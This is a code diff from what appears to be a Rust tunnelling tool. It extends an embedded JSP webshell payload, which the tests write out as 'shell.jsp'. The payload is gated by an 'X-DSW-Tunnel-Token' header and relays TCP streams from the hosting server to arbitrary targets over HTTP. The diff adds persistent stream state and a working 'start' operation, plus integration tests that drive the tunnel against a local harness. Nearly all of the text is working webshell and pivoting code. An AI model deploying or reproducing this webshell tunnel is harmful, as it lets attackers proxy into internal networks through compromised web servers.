@@ -494,10 +494,8 @@ static DswStream openTarget(String target, byte[] tid, int sid, long pw) {
             port = Integer.parseInt(target.substring(idx + 1));
         }
         if (host.isEmpty() || port <= 0 || port > 65535) return null;
-        Socket socket = new Socket();
-        socket.connect(new InetSocketAddress(host, port), 5000);
-        SocketChannel ch = socket.getChannel();
-        if (ch == null) { socket.close(); return null; }
+        SocketChannel ch = SocketChannel.open();
+        ch.socket().connect(new InetSocketAddress(host, port), 5000);
         ch.configureBlocking(false);
         return new DswStream(ch, tid, sid, pw);
     } catch (Exception e) {
@@ -516,6 +514,188 @@ static String jsonEsc(String text) {
         else if (c >= 32) sb.append(c);
     }
     return sb.toString();
+}
+static final Object PERSIST_LOCK = new Object();
+static long PERSIST_GEN = 0;
+static final class DswCursorMismatch extends Exception {
+    DswCursorMismatch() { super("cursor"); }
+}
+static final class DswPersistState {
+    Map<Integer, DswStream> streams = new HashMap<Integer, DswStream>();
+    ByteArrayOutputStream outbox = new ByteArrayOutputStream();
+    long outBase = 0;
+    byte[] inbuf = EMPTY;
+    boolean initialized = false;
+}
+static DswPersistState PERSIST = new DswPersistState();
+static void dswResetPersist() {
+    synchronized (PERSIST_LOCK) {
+        PERSIST_GEN++;
+        for (DswStream st : PERSIST.streams.values()) st.close();
+        PERSIST.streams.clear();
+        PERSIST.outbox.reset();
+        PERSIST.outBase = 0;
+        PERSIST.inbuf = EMPTY;
+        PERSIST.initialized = true;
+    }
+}
+static long dswPersistentBegin(long cursor) throws DswCursorMismatch {
+    synchronized (PERSIST_LOCK) {
+        PERSIST.initialized = true;
+        long end = PERSIST.outBase + (long) PERSIST.outbox.size();
+        if (cursor < PERSIST.outBase || cursor > end) throw new DswCursorMismatch();
+        long cut = cursor - PERSIST.outBase;
+        if (cut > 0) {
+            byte[] all = PERSIST.outbox.toByteArray();
+            PERSIST.outbox.reset();
+            PERSIST.outbox.write(all, (int) cut, all.length - (int) cut);
+            PERSIST.outBase = cursor;
+        }
+        return PERSIST_GEN;
+    }
+}
+static void dswPersistentLoop(String base, long cursor, int maxMs, long gen, ServletOutputStream so) {
+    long sentPos = cursor;
+    boolean sawOpen = false;
+    long deadline = System.currentTimeMillis() + maxMs;
+    while (System.currentTimeMillis() < deadline) {
+        if (new File(base + ".stop").exists()) break;
+        byte[] chunk = null;
+        boolean emptyAfterOpen = false;
+        boolean aborted = false;
+        synchronized (PERSIST_LOCK) {
+            if (PERSIST_GEN != gen) {
+                aborted = true;
+            } else {
+                byte[] data = concat(PERSIST.inbuf, takeQueue(base));
+                int off = 0;
+                int total = data.length;
+                while (total - off >= 24) {
+                    if ((data[off] & 255) != 1) { off = total; break; }
+                    int typ = data[off + 1] & 255;
+                    byte[] tid = Arrays.copyOfRange(data, off + 4, off + 12);
+                    int sid = readI32(data, off + 12);
+                    int seq = readI32(data, off + 16);
+                    int plen = readI32(data, off + 20);
+                    if (plen < 0 || plen > 65536 || off + 24 + plen > total) break;
+                    byte[] payload = Arrays.copyOfRange(data, off + 24, off + 24 + plen);
+                    off += 24 + plen;
+                    if (typ == 7) { enc(PERSIST.outbox, tid, 7, 0, 0, EMPTY); continue; }
+                    if (typ == 1) {
+                        sawOpen = true;
+                        if (PERSIST.streams.containsKey(sid) || plen < 4) {
+                            enc(PERSIST.outbox, tid, 6, sid, 0, EMPTY);
+                            continue;
+                        }
+                        long pw = readU32(payload, 0);
+                        String target = new String(payload, 4, plen - 4, StandardCharsets.UTF_8).trim();
+                        if (badTarget(target)) {
+                            enc(PERSIST.outbox, tid, 6, sid, 0, EMPTY);
+                            continue;
+                        }
+                        DswStream st = openTarget(target, tid, sid, pw);
+                        if (st == null) {
+                            enc(PERSIST.outbox, tid, 6, sid, 0, EMPTY);
+                            continue;
+                        }
+                        PERSIST.streams.put(sid, st);
+                        enc(PERSIST.outbox, tid, 2, sid, 0, u32(INIT_WIN));
+                        continue;
+                    }
+                    DswStream st = PERSIST.streams.get(sid);
+                    if (st == null) continue;
+                    if (typ == 3) {
+                        st.recvWindow -= plen;
+                        st.out.write(payload, 0, plen);
+                    } else if (typ == 4 && plen == 4) {
+                        st.sendWindow += readU32(payload, 0);
+                    } else if (typ == 5) {
+                        st.clientFin = true;
+                    } else if (typ == 6) {
+                        st.close();
+                        PERSIST.streams.remove(sid);
+                    }
+                }
+                if (off < total) PERSIST.inbuf = Arrays.copyOfRange(data, off, total);
+                else PERSIST.inbuf = EMPTY;
+                Iterator<Map.Entry<Integer, DswStream>> it = PERSIST.streams.entrySet().iterator();
+                while (it.hasNext()) {
+                    DswStream st = it.next().getValue();
+                    if (st.out.size() > 0) {
+                        byte[] arr = st.out.toByteArray();
+                        st.out.reset();
+                        try {
+                            ByteBuffer wb = ByteBuffer.wrap(arr);
+                            int written = st.ch.write(wb);
+                            if (written > 0) {
+                                st.acked += written;
+                                if (written < arr.length) st.out.write(arr, written, arr.length - written);
+                                if (st.acked >= INIT_WIN / 2) {
+                                    long delta = st.acked;
+                                    st.acked = 0;
+                                    st.recvWindow += delta;
+                                    enc(PERSIST.outbox, st.tid, 4, st.sid, 0, u32(delta));
+                                }
+                            } else {
+                                st.out.write(arr, 0, arr.length);
+                            }
+                        } catch (Exception e) {
+                            enc(PERSIST.outbox, st.tid, 6, st.sid, 0, EMPTY);
+                            st.close();
+                            it.remove();
+                            continue;
+                        }
+                    }
+                    if (st.clientFin && st.out.size() == 0 && !st.shut) {
+                        try { st.ch.socket().shutdownOutput(); } catch (Exception e) {}
+                        st.shut = true;
+                    }
+                    if (!st.targetFin && st.sendWindow > 0 && PERSIST.outbox.size() < 262144) {
+                        try {
+                            int want = (int) Math.min(MAX_FRAME, st.sendWindow);
+                            ByteBuffer rb = ByteBuffer.allocate(want);
+                            int n = st.ch.read(rb);
+                            if (n < 0) {
+                                enc(PERSIST.outbox, st.tid, 5, st.sid, st.seq++, EMPTY);
+                                st.targetFin = true;
+                            } else if (n > 0) {
+                                st.sendWindow -= n;
+                                enc(PERSIST.outbox, st.tid, 3, st.sid, st.seq++, Arrays.copyOf(rb.array(), n));
+                            }
+                        } catch (Exception e) {
+                            enc(PERSIST.outbox, st.tid, 6, st.sid, 0, EMPTY);
+                            st.close();
+                            it.remove();
+                            continue;
+                        }
+                    }
+                    if (st.targetFin && st.clientFin && st.out.size() == 0) {
+                        st.close();
+                        it.remove();
+                    }
+                }
+                long end = PERSIST.outBase + (long) PERSIST.outbox.size();
+                if (end > sentPos) {
+                    byte[] all = PERSIST.outbox.toByteArray();
+                    int from = (int) (sentPos - PERSIST.outBase);
+                    chunk = Arrays.copyOfRange(all, from, all.length);
+                    sentPos = end;
+                }
+                emptyAfterOpen = sawOpen && PERSIST.streams.isEmpty();
+            }
+        }
+        if (aborted) break;
+        if (chunk != null && chunk.length > 0) {
+            try {
+                so.write(chunk);
+                so.flush();
+            } catch (Exception e) {
+                break;
+            }
+        }
+        if (emptyAfterOpen) break;
+        try { Thread.sleep(10); } catch (Exception e) {}
+    }
 }
 %><%
 String tk = request.getHeader("X-DSW-Tunnel-Token");
@@ -585,7 +765,8 @@ if (op.equals("ping")) {
 }
 if (op.equals("start")) {
     response.setContentType("application/json");
-    out.print("{\"ok\":false,\"error\":\"persistent daemon unavailable\"}");
+    dswResetPersist();
+    out.print("{\"ok\":true,\"persistent\":true,\"fresh\":true}");
     return;
 }
 if (op.equals("resolve")) {
@@ -661,6 +842,7 @@ if (op.equals("stop")) {
 }
 if (op.equals("destroy")) {
     response.setContentType("application/json");
+    dswResetPersist();
     synchronized (QLOCK) {
         new File(base).delete();
         new File(base + ".stop").delete();
@@ -775,120 +957,25 @@ try {
 } catch (Exception e) {}
 if (maxMs < 200) maxMs = 200;
 if (maxMs > 30000) maxMs = 30000;
+long cursor = 0L;
+try {
+    String cs = request.getParameter("cursor");
+    if (cs != null) cursor = Math.max(0L, Long.parseLong(cs.trim()));
+} catch (Exception e) {}
 new File(base + ".stop").delete();
+long persistGen;
+try {
+    persistGen = dswPersistentBegin(cursor);
+} catch (DswCursorMismatch e) {
+    response.setStatus(409);
+    response.setContentType("text/plain");
+    out.print("DAEMON_CURSOR_ERR");
+    return;
+}
 response.setContentType("application/octet-stream");
 ServletOutputStream so = response.getOutputStream();
 so.flush();
-long deadline = System.currentTimeMillis() + maxMs;
-HashMap<Integer, DswStream> streams = new HashMap<Integer, DswStream>();
-byte[] inbuf = EMPTY;
-boolean sawOpen = false;
-while (System.currentTimeMillis() < deadline) {
-    if (new File(base + ".stop").exists()) break;
-    byte[] data = concat(inbuf, takeQueue(base));
-    int off = 0;
-    int total = data.length;
-    ByteArrayOutputStream pending = new ByteArrayOutputStream();
-    while (total - off >= 24) {
-        if ((data[off] & 255) != 1) { off = total; break; }
-        int typ = data[off + 1] & 255;
-        byte[] tid = Arrays.copyOfRange(data, off + 4, off + 12);
-        int sid = readI32(data, off + 12);
-        int seq = readI32(data, off + 16);
-        int plen = readI32(data, off + 20);
-        if (plen < 0 || plen > 65536 || off + 24 + plen > total) break;
-        byte[] payload = Arrays.copyOfRange(data, off + 24, off + 24 + plen);
-        off += 24 + plen;
-        if (typ == 7) { enc(pending, tid, 7, 0, 0, EMPTY); continue; }
-        if (typ == 1) {
-            sawOpen = true;
-            if (streams.containsKey(sid) || plen < 4) { enc(pending, tid, 6, sid, 0, EMPTY); continue; }
-            long pw = readU32(payload, 0);
-            String target = new String(payload, 4, plen - 4, StandardCharsets.UTF_8).trim();
-            if (badTarget(target)) { enc(pending, tid, 6, sid, 0, EMPTY); continue; }
-            DswStream st = openTarget(target, tid, sid, pw);
-            if (st == null) { enc(pending, tid, 6, sid, 0, EMPTY); continue; }
-            streams.put(sid, st);
-            enc(pending, tid, 2, sid, 0, u32(INIT_WIN));
-            continue;
-        }
-        DswStream st = streams.get(sid);
-        if (st == null) continue;
-        if (typ == 3) {
-            st.recvWindow -= plen;
-            st.out.write(payload, 0, plen);
-        } else if (typ == 4 && plen == 4) {
-            st.sendWindow += readU32(payload, 0);
-        } else if (typ == 5) {
-            st.clientFin = true;
-        } else if (typ == 6) {
-            st.close();
-            streams.remove(sid);
-        }
-    }
-    if (off < total) inbuf = Arrays.copyOfRange(data, off, total); else inbuf = EMPTY;
-    Iterator<Map.Entry<Integer, DswStream>> it = streams.entrySet().iterator();
-    while (it.hasNext()) {
-        DswStream st = it.next().getValue();
-        if (st.out.size() > 0) {
-            byte[] arr = st.out.toByteArray();
-            st.out.reset();
-            try {
-                ByteBuffer wb = ByteBuffer.wrap(arr);
-                int written = st.ch.write(wb);
-                if (written > 0) {
-                    st.acked += written;
-                    if (written < arr.length) st.out.write(arr, written, arr.length - written);
-                    if (st.acked >= INIT_WIN / 2) {
-                        long delta = st.acked;
-                        st.acked = 0;
-                        st.recvWindow += delta;
-                        enc(pending, st.tid, 4, st.sid, 0, u32(delta));
-                    }
-                }
-            } catch (Exception e) {
-                enc(pending, st.tid, 6, st.sid, 0, EMPTY);
-                st.close();
-                it.remove();
-                continue;
-            }
-        }
-        if (st.clientFin && st.out.size() == 0 && !st.shut) {
-            try { st.ch.socket().shutdownOutput(); } catch (Exception e) {}
-            st.shut = true;
-        }
-        if (!st.targetFin && st.sendWindow > 0) {
-            try {
-                int want = (int) Math.min(MAX_FRAME, st.sendWindow);
-                ByteBuffer rb = ByteBuffer.allocate(want);
-                int n = st.ch.read(rb);
-                if (n < 0) {
-                    enc(pending, st.tid, 5, st.sid, st.seq++, EMPTY);
-                    st.targetFin = true;
-                } else if (n > 0) {
-                    st.sendWindow -= n;
-                    enc(pending, st.tid, 3, st.sid, st.seq++, Arrays.copyOf(rb.array(), n));
-                }
-            } catch (Exception e) {
-                enc(pending, st.tid, 6, st.sid, 0, EMPTY);
-                st.close();
-                it.remove();
-                continue;
-            }
-        }
-        if (st.targetFin && st.clientFin && st.out.size() == 0) {
-            st.close();
-            it.remove();
-        }
-    }
-    if (pending.size() > 0) {
-        so.write(pending.toByteArray());
-        so.flush();
-    }
-    if (sawOpen && streams.isEmpty()) break;
-    try { Thread.sleep(10); } catch (Exception e) {}
-}
-for (DswStream st : streams.values()) st.close();
+dswPersistentLoop(base, cursor, maxMs, persistGen, so);
 so.flush();
 return;
 %>"###;
@@ -5360,6 +5447,10 @@ mod tests {
                 assert!(payload.contains("handleHttpDuplex"));
                 assert!(payload.contains("http_duplex"));
                 assert!(payload.contains("DSW_DISABLE_WS"));
+            } else if runtime == TunnelRuntime::Jsp {
+                assert!(!payload.contains("persistent daemon unavailable"));
+                assert!(payload.contains("dswPersistentLoop"));
+                assert!(payload.contains(r#"persistent\":true"#));
             } else {
                 assert!(payload.contains("persistent daemon unavailable"));
             }
@@ -5506,6 +5597,116 @@ mod tests {
             .expect("JSP 清空后再次投递");
         assert_eq!(id2, 2, "清空后 id 应单调递增");
         client.destroy();
+        drop(harness_proc);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn jsp_template_persistent_state_resumes_stream_across_pull_windows() {
+        let Some((harness, servlet)) = jsp_harness_prereqs() else {
+            return;
+        };
+        let dir =
+            std::env::temp_dir().join(format!("dsw-jsp-persist-{}", uuid::Uuid::new_v4().simple()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let token = "jsp-harness-persist-token";
+        let hash = crate::policy::sha256_hex(token);
+        let payload = build_payload(TunnelRuntime::Jsp, &hash).expect("构建 JSP 载荷");
+        let jsp_path = dir.join("shell.jsp");
+        std::fs::write(&jsp_path, payload).unwrap();
+        let tmpdir = dir.join("tmp");
+        std::fs::create_dir_all(&tmpdir).unwrap();
+        let harness_proc = start_jsp_harness(&harness, &servlet, &jsp_path, &tmpdir, &[]);
+
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let target_addr = listener.local_addr().unwrap().to_string();
+        let target = std::thread::spawn(move || {
+            use std::io::{Read, Write};
+            let (mut sock, _) = listener.accept().unwrap();
+            let mut byte = [0u8; 1];
+            sock.read_exact(&mut byte).unwrap();
+            sock.write_all(b"one").unwrap();
+            sock.flush().unwrap();
+            sock.read_exact(&mut byte).unwrap();
+            sock.write_all(b"two").unwrap();
+            sock.flush().unwrap();
+        });
+
+        let settings = dosword_sdk::domain::AppSettings::default();
+        let client = crate::tunnel::webshell::PhpCarrierClient::new(
+            format!("http://127.0.0.1:{}/shell.jsp", harness_proc.port),
+            token,
+            &settings,
+        );
+        assert!(
+            client.ensure_persistent(),
+            "JSP ?op=start 应声明 persistent=true"
+        );
+        assert!(client.is_persistent());
+
+        let mut engine = crate::tunnel::mux::MuxEngine::new(
+            client.wire_id(),
+            crate::tunnel::mux::Role::Client,
+            crate::tunnel::mux::MuxConfig::default(),
+        );
+        let sid = engine.open_stream_to(&target_addr).unwrap();
+        let open_frames = engine.take_outbound();
+        client.push_frames(&open_frames).expect("推送 OPEN 帧");
+        let mut saw_open_ok = false;
+        client
+            .pull_stream(300, |frame| {
+                if frame.frame_type == crate::tunnel::frame::FrameType::OpenOk {
+                    saw_open_ok = true;
+                }
+                let _ = engine.ingest(frame);
+                true
+            })
+            .expect("第一 pull 窗口：OPEN_OK");
+        assert!(saw_open_ok, "应收到 OPEN_OK");
+
+        let _ = engine.send_data(sid, b"a").expect("发送第一段数据");
+        client
+            .push_frames(&engine.take_outbound())
+            .expect("推送第一段 DATA");
+        let mut first_data = Vec::new();
+        client
+            .pull_stream(400, |frame| {
+                if frame.frame_type == crate::tunnel::frame::FrameType::Data {
+                    first_data.extend_from_slice(&frame.payload);
+                }
+                true
+            })
+            .expect("第二 pull 窗口");
+        assert_eq!(first_data, b"one", "第二窗口应收到目标回显");
+
+        let _ = engine.send_data(sid, b"b").expect("发送第二段数据");
+        client
+            .push_frames(&engine.take_outbound())
+            .expect("推送第二段 DATA");
+        let mut second_data = Vec::new();
+        let mut saw_half_close = false;
+        client
+            .pull_stream(400, |frame| {
+                match frame.frame_type {
+                    crate::tunnel::frame::FrameType::Data => {
+                        second_data.extend_from_slice(&frame.payload);
+                    }
+                    crate::tunnel::frame::FrameType::HalfClose => {
+                        saw_half_close = true;
+                    }
+                    _ => {}
+                }
+                true
+            })
+            .expect("第三 pull 窗口应恢复同一目标流");
+        assert_eq!(
+            second_data, b"two",
+            "跨 pull 窗口应保持目标流并收到后续数据"
+        );
+        assert!(saw_half_close, "目标关闭应转发 HALF_CLOSE");
+
+        client.destroy();
+        let _ = target.join();
         drop(harness_proc);
         let _ = std::fs::remove_dir_all(&dir);
     }
